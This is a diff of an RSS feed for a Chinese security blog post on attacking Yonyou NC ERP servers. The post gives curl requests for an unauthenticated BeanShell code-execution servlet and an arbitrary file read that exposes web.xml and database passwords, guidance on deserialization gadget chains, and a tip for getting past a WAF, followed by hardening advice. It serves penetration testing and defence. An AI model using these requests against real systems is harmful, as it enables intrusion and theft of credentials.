@@ -1,17 +1,59 @@
-<?xml version="1.0" encoding="utf-8" standalone="yes"?><rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom"><channel><title>ERP on SoulJian小站</title><link>https://www.souljian.cn/tags/erp/</link><description>Recent content in ERP on SoulJian小站</description><generator>Hugo -- gohugo.io</generator><language>zh-cn</language><lastBuildDate>Sun, 30 Aug 2026 10:00:00 +0800</lastBuildDate><atom:link href="https://www.souljian.cn/tags/erp/index.xml" rel="self" type="application/rss+xml"/><item><title>用友NC反序列化与接口RCE利用</title><link>https://www.souljian.cn/p/751088181/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088181/</guid><description>&lt;h2 id="一用友-nc-rce-利用链"&gt;一、用友 NC RCE 利用链
-&lt;/h2&gt;&lt;img src="https://www.souljian.cn/img/yongyou-nc-rce.svg" alt="用友 NC RCE 利用链" /&gt;
-&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;① 发现 NC → ② UAPortal 反序列化 → ③ NCFind 路径穿越 → ④ RCE&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;h2 id="二利用步骤"&gt;二、利用步骤
-&lt;/h2&gt;&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;UAPortal 反序列化：
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; POST /uaportal/dispatcher
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; Content-Type: application/x-www-form-urlencoded
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; → ysoserial payload → RCE
+<?xml version="1.0" encoding="utf-8" standalone="yes"?><rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom"><channel><title>ERP on SoulJian小站</title><link>https://www.souljian.cn/tags/erp/</link><description>Recent content in ERP on SoulJian小站</description><generator>Hugo -- gohugo.io</generator><language>zh-cn</language><lastBuildDate>Sat, 28 Nov 2026 19:40:00 +0800</lastBuildDate><atom:link href="https://www.souljian.cn/tags/erp/index.xml" rel="self" type="application/rss+xml"/><item><title>用友 NC 常见入口：bsh 命令执行与任意文件读取</title><link>https://www.souljian.cn/p/751088181/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088181/</guid><description>&lt;h2 id="第一屏先找入口不先找-cve"&gt;第一屏：先找入口，不先找 CVE
+&lt;/h2&gt;&lt;p&gt;用友 NC 的问题更多是&amp;quot;接口天生没鉴权&amp;quot;，而不是某个编号漏洞。按下面顺序试，命中率最高：&lt;/p&gt;
+&lt;table&gt;
+&lt;thead&gt;
+&lt;tr&gt;
+&lt;th&gt;入口&lt;/th&gt;
+&lt;th&gt;路径&lt;/th&gt;
+&lt;th&gt;能干什么&lt;/th&gt;
+&lt;/tr&gt;
+&lt;/thead&gt;
+&lt;tbody&gt;
+&lt;tr&gt;
+&lt;td&gt;BeanShell 控制台&lt;/td&gt;
+&lt;td&gt;&lt;code&gt;/servlet/~ic/bsh.servlet.BshServlet&lt;/code&gt;&lt;/td&gt;
+&lt;td&gt;直接执行 Java 代码，等价命令执行&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;任意文件读取&lt;/td&gt;
+&lt;td&gt;&lt;code&gt;/NCFindWeb?service=IPreAlertConfigService&amp;amp;filename=WEB-INF/web.xml&lt;/code&gt;&lt;/td&gt;
+&lt;td&gt;读配置、读源码、找数据库口令&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;UAP 系列服务&lt;/td&gt;
+&lt;td&gt;&lt;code&gt;/uapws/service&lt;/code&gt; 下的 SOAP 接口&lt;/td&gt;
+&lt;td&gt;部分接口未鉴权，可反序列化或调内部方法&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;登录页&lt;/td&gt;
+&lt;td&gt;&lt;code&gt;/nccloud/&lt;/code&gt;、&lt;code&gt;/portal/&lt;/code&gt;&lt;/td&gt;
+&lt;td&gt;判断版本与部署形态的入口&lt;/td&gt;
+&lt;/tr&gt;
+&lt;/tbody&gt;
+&lt;/table&gt;
+&lt;p&gt;NC 老版本（NC57/NC63/NC65）里 BshServlet 命中率最高；NCCloud 新版多数已下掉，先试文件读取。&lt;/p&gt;
+&lt;h2 id="最小验证只做无害动作"&gt;最小验证（只做无害动作）
+&lt;/h2&gt;&lt;figure class="codeblock" data-lang="Shell"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# 1. 文件读取：能读到 web.xml 就是真的通&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;curl -s &lt;span class="s2"&gt;&amp;#34;http://target/NCFindWeb?service=IPreAlertConfigService&amp;amp;filename=WEB-INF/web.xml&amp;#34;&lt;/span&gt; &lt;span class="p"&gt;|&lt;/span&gt; head -20
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;NCFind 路径穿越：
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; GET /NCFindWay?unitid=..%5c..%5c..%5c..%5c..%5c..%5cwindows%5cwin.ini&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;h2 id="三防御加固"&gt;三、防御加固
-&lt;/h2&gt;&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;升级到官方安全版本
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;WAF 拦截反序列化 payload
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;关闭不必要端口（8080/8090/8181）&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;h2 id="四小结"&gt;四、小结
-&lt;/h2&gt;&lt;p&gt;用友 NC 是国产 ERP 漏洞最多的系统之一。防御核心是&lt;strong&gt;升级版本 + WAF 防护&lt;/strong&gt;。&lt;/p&gt;</description></item></channel></rss>
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# 2. bsh：先打印版本，不执行业务命令&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;curl -s -X POST &lt;span class="s2"&gt;&amp;#34;http://target/servlet/~ic/bsh.servlet.BshServlet&amp;#34;&lt;/span&gt; &lt;span class="se"&gt;\
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; -d &lt;span class="s1"&gt;&amp;#39;bsh.script=print(java.lang.Runtime.version())&amp;#39;&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
+&lt;p&gt;回显里有 &lt;code&gt;1.8&lt;/code&gt; 之类就是打穿了。&lt;strong&gt;不要在客户生产上跑 &lt;code&gt;id&lt;/code&gt;、&lt;code&gt;whoami&lt;/code&gt; 之外的命令&lt;/strong&gt;，也不要写文件。&lt;/p&gt;
+&lt;h2 id="反序列化那条路"&gt;反序列化那条路
+&lt;/h2&gt;&lt;p&gt;BshServlet 被封时，走 UAP 的 SOAP 接口：请求体里是序列化数据，服务端用 CommonsCollections 之类反序列化。这条路的门槛是找 gadget，工具里现成的 CC 链能用，但要注意目标 JDK 版本和依赖版本，8u71 之后 &lt;code&gt;AnnotationInvocationHandler&lt;/code&gt; 这条路基本堵死，要换 &lt;code&gt;TemplatesImpl&lt;/code&gt; 或 &lt;code&gt;BadAttributeValueExpException&lt;/code&gt;。&lt;/p&gt;
+&lt;h2 id="打不通怎么查"&gt;打不通怎么查
+&lt;/h2&gt;&lt;ul&gt;
+&lt;li&gt;&lt;strong&gt;404 不是路径错就是版本新&lt;/strong&gt;：先把 &lt;code&gt;/servlet/&lt;/code&gt; 下的探测做完，再试 &lt;code&gt;/nccloud/&lt;/code&gt;。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;500 带 Java 栈&lt;/strong&gt;：接口在，但参数格式不对，栈里的类名就是下一步的线索。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;302 回登录页&lt;/strong&gt;：过滤器生效了，换未鉴权的 service 路径。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;响应被截断&lt;/strong&gt;：文件读取有长度限制，分段读或换文件。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;WAF 拦 &lt;code&gt;bsh.script&lt;/code&gt;&lt;/strong&gt;：改成分块或 POST body 编码，别只换 UA。&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h2 id="加固"&gt;加固
+&lt;/h2&gt;&lt;ol&gt;
+&lt;li&gt;&lt;code&gt;web.xml&lt;/code&gt; 里删掉或屏蔽 &lt;code&gt;bsh.servlet.BshServlet&lt;/code&gt; 的 servlet 映射——最有效，不用升级也能挡住。&lt;/li&gt;
+&lt;li&gt;网关层对 &lt;code&gt;/NCFindWeb&lt;/code&gt;、&lt;code&gt;/servlet/*&lt;/code&gt;、&lt;code&gt;/uapws/*&lt;/code&gt; 做路径白名单，只放业务需要的。&lt;/li&gt;
+&lt;li&gt;打官方补丁，NC 的补丁按版本发，别拿 NC65 的补丁往 NC57 上打。&lt;/li&gt;
+&lt;li&gt;部署在公网的一律收到内网，NC 本来就不该直接对外。&lt;/li&gt;
+&lt;/ol&gt;</description></item></channel></rss>
